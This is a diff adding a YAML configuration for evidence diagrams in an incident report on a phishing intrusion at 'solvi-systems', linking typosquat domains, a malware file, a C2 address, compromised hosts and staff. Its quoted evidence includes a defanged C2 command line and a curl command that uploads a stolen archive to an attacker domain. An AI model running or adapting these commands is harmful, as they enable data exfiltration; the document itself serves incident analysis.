@@ -1,0 +1,78 @@
+# Evidence diagrams shown above a report.
+# ---------------------------------------------------------------------------
+# Key: the report's file name without ".md". A report without an entry shows
+# its timeline without a diagram.
+#
+# Rule: only entities named in the report, joined only where a sentence in the
+# report documents the connection. `quote` is that sentence, copied from it.
+#
+#   size        canvas width and height of the wide and tall (phone) drawings
+#   techniques  timeline step (0 = first) -> rows of the ATT&CK table (0 = first)
+#   nodes       kind: domain, ip, person, host, file or account (sets the colour)
+#               step: timeline step at which the entity first appears
+#               wide / tall: [x, y] in each drawing
+#   edges       from, to, step, quote; bend: 1 or -1 curves the line to one side
+
+solvi-systems:
+  size: {wide: [1140, 372], tall: [360, 690]}
+  techniques: {"0": [0], "1": [1], "2": [2], "3": [3], "4": [4], "6": [5], "7": [6], "8": [7]}
+  nodes:
+    - {id: mail, label: "eco-awareness-updates[.]net", kind: domain, step: 1, wide: [132, 70], tall: [104, 30]}
+    - {id: lure, label: "news-on-industry[.]com", kind: domain, step: 1, wide: [132, 250], tall: [262, 106]}
+    - {id: carla, label: "Carla Wharton", kind: person, step: 1, wide: [318, 160], tall: [180, 182]}
+    - {id: jusp, label: "JUSP-LAPTOP", kind: host, step: 1, wide: [486, 160], tall: [180, 262]}
+    - {id: bug, label: "ecobug.exe", kind: file, step: 2, wide: [650, 62], tall: [76, 334]}
+    - {id: c2, label: "98[.]117[.]26[.]236", kind: ip, step: 3, wide: [850, 62], tall: [104, 414]}
+    - {id: acct, label: "gu@rd!an", kind: account, step: 4, wide: [720, 178], tall: [292, 334]}
+    - {id: sj9v, label: "SJ9V-MACHINE", kind: host, step: 6, wide: [600, 318], tall: [180, 488]}
+    - {id: alexei, label: "Alexei Petrov", kind: person, step: 6, wide: [400, 318], tall: [300, 440]}
+    - {id: zip, label: "CollectedData.zip", kind: file, step: 7, wide: [772, 318], tall: [180, 568]}
+    - {id: api, label: "eco-awareness-update[.]net", kind: domain, step: 8, wide: [1016, 318], tall: [180, 648]}
+  edges:
+    - from: mail
+      to: carla
+      step: 1
+      bend: {wide: 1, tall: 1}
+      quote: "Phishing email delivered to Sales Rep Carla Wharton via twin typosquat infrastructure."
+    - from: lure
+      to: carla
+      step: 1
+      bend: {wide: -1, tall: -1}
+      quote: "hxxp://news-on-industry[.]com/search/online/files/public/Energy_Industry_Trends_2024_4_Solvi.docx"
+    - from: carla
+      to: jusp
+      step: 1
+      quote: "Carla Wharton (cawharton), a Sales Representative on host JUSP-LAPTOP"
+    - from: jusp
+      to: bug
+      step: 2
+      bend: {wide: -1, tall: -1}
+      quote: "User executes the malicious link; ecobug.exe payload successfully dropped."
+    - from: bug
+      to: c2
+      step: 3
+      bend: {wide: 0, tall: 1}
+      quote: "ecobug.exe –timeout 6000 –dest 98[.]117[.]26[.]236 –port 1337"
+    - from: jusp
+      to: acct
+      step: 4
+      bend: {wide: -1, tall: -1}
+      quote: "Once active on JUSP-LAPTOP, the threat actor spawned localized commands to create an access bridge, provisioning a permanent local administrator backdoor"
+    - from: jusp
+      to: sj9v
+      step: 6
+      bend: {wide: 1, tall: 0}
+      quote: "the adversary moved laterally across the network segment on May 27, 2024, at 16:23:10 UTC, successfully compromising SJ9V-MACHINE"
+    - from: sj9v
+      to: alexei
+      step: 6
+      bend: {wide: 0, tall: -1}
+      quote: "This host belonged to Alexei Petrov, the Docks Customer Success Manager."
+    - from: sj9v
+      to: zip
+      step: 7
+      quote: "SDLC documents copied from network shares and compressed to a local archive."
+    - from: zip
+      to: api
+      step: 8
+      quote: "curl -F ‘file=@C:\\DataExfil\\CollectedData.zip’ hxxps://api[.]eco-awareness-update[.]net/upload"
